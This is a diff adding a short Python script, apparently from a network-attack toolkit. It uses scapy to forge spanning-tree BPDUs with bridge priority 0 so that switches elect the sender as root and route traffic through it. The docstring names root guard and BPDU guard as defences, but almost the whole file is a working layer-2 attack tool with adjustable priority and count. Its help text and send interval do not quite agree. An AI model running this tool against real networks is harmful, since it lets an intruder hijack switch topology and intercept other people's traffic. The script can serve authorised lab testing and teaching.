@@ -1,0 +1,19 @@
+#!/usr/bin/env python3
+"""STP root claim: send spanning-tree BPDUs with a better (lower) bridge ID than the real root, so
+the switches re-elect the attacker as root and send traffic through it. The defences: root guard on
+ports that must never lead to the root, and BPDU guard on ports where no switch belongs."""
+from pyite_attack import my_mac, parser, send
+
+p = parser(__doc__.splitlines()[0])
+p.add_argument("--priority", type=int, default=0, help="bridge priority to claim (default 0, the best)")
+p.add_argument("-c", "--count", type=int, default=10, help="BPDUs to send (default 10, one every 2 s)")
+a = p.parse_args()
+
+from scapy.all import LLC, STP, Dot3  # noqa: E402
+
+mac = my_mac(a.iface)
+bpdu = (Dot3(src=mac, dst="01:80:c2:00:00:00") / LLC(dsap=0x42, ssap=0x42, ctrl=3)
+        / STP(rootid=a.priority, rootmac=mac, pathcost=0, bridgeid=a.priority, bridgemac=mac, portid=0x8001,
+              maxage=20, hellotime=2, fwddelay=15))
+print(f"claiming root with bridge ID {a.priority}.{mac}")
+send((bpdu for _ in range(a.count)), a.iface, 0.5, "bpdu-root")
